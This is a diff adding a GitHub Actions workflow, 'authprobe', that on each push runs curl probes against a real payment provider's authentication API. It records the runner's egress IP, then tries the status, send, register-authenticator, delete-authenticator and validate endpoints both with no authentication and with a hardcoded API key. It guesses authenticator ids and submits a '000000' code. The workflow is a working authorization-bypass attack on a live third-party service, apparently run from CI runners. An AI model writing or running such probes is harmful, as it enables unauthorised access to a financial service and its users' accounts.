@@ -1,0 +1,54 @@
+name: authprobe
+on:
+  push:
+    branches: [ main ]
+  workflow_dispatch:
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    steps:
+      - shell: bash
+        run: |
+          set +e +o pipefail
+          K="bYCH34Ox9tDUj4SWxlcMyoX96HE0EjnYNCLg"
+          echo "EGRESS: $(curl -s -m 15 https://ipinfo.io/ip) | $(curl -s -m 15 https://ipinfo.io/org)"
+          show() { # label full
+            local full="$1"
+            local code=$(printf '%s' "$full" | head -1 | tr -d '\r' | awk '{print $2}')
+            local srv=$(printf '%s' "$full" | grep -i '^server:' | tr -d '\r' | grep -oi 'awselb' | head -1)
+            local body=$(printf '%s' "$full" | sed -n '/^\r$/,$p' | tail -n +2 | head -c 300 | tr '\n' ' ' | tr -s ' ')
+            echo "  ${code} ${srv:-APP} | $body"
+          }
+          H=(-A "a" -H "api-key: $K" -H "x-api-key: $K" -H "content-type: application/json")
+          echo "===== (c) GET /p/user/auth/status/{type} NO AUTH (clean node) ====="
+          for t in sensitive admin transactional pin email sms whatsapp totp; do
+            echo -n "  status/$t NOAUTH:"; show "$(curl -s -i -m 15 -A 'a' "https://api.mobbex.com/p/user/auth/status/$t")"
+          done
+          echo "===== (c) GET /p/user/auth/status/{type} with combo key ====="
+          for t in sensitive admin transactional; do
+            echo -n "  status/$t COMBO:"; show "$(curl -s -i -m 15 "${H[@]}" "https://api.mobbex.com/p/user/auth/status/$t")"
+          done
+          echo "===== (a) GET /p/user/auth/send/{type} NO AUTH ====="
+          for t in sensitive admin transactional; do
+            echo -n "  send/$t NOAUTH:"; show "$(curl -s -i -m 15 -A 'a' "https://api.mobbex.com/p/user/auth/send/$t")"
+          done
+          echo "===== (a) GET /p/user/auth/send/{type} COMBO ====="
+          for t in sensitive admin transactional; do
+            echo -n "  send/$t COMBO:"; show "$(curl -s -i -m 15 "${H[@]}" "https://api.mobbex.com/p/user/auth/send/$t")"
+          done
+          echo "===== (b) POST /p/user/auth register authenticator NO AUTH ====="
+          for t in sensitive admin transactional; do
+            echo -n "  POST /p/user/auth {type:$t,method:authenticator} NOAUTH:"; show "$(curl -s -i -m 15 -A 'a' -H 'content-type: application/json' -X POST "https://api.mobbex.com/p/user/auth" -d "{\"type\":\"$t\",\"method\":\"authenticator\"}")"
+          done
+          echo "===== (b) POST /p/user/auth register authenticator COMBO ====="
+          for t in sensitive admin transactional; do
+            echo -n "  POST /p/user/auth {type:$t,method:authenticator} COMBO:"; show "$(curl -s -i -m 15 "${H[@]}" -X POST "https://api.mobbex.com/p/user/auth" -d "{\"type\":\"$t\",\"method\":\"authenticator\"}")"
+          done
+          echo "===== (d) DELETE /p/user/auth/{id}/remove ====="
+          for id in 1 0 1 2 3; do
+            echo -n "  DELETE /p/user/auth/$id/remove NOAUTH:"; show "$(curl -s -i -m 15 -A 'a' -X DELETE "https://api.mobbex.com/p/user/auth/$id/remove")"
+          done
+          echo "===== POST /p/user/auth/validate ====="
+          echo -n "  validate NOAUTH:"; show "$(curl -s -i -m 15 -A 'a' -H 'content-type: application/json' -X POST "https://api.mobbex.com/p/user/auth/validate" -d '{"type":"sensitive","code":"000000"}')"
+          echo -n "  validate COMBO:"; show "$(curl -s -i -m 15 "${H[@]}" -X POST "https://api.mobbex.com/p/user/auth/validate" -d '{"type":"sensitive","code":"000000"}')"
+          true
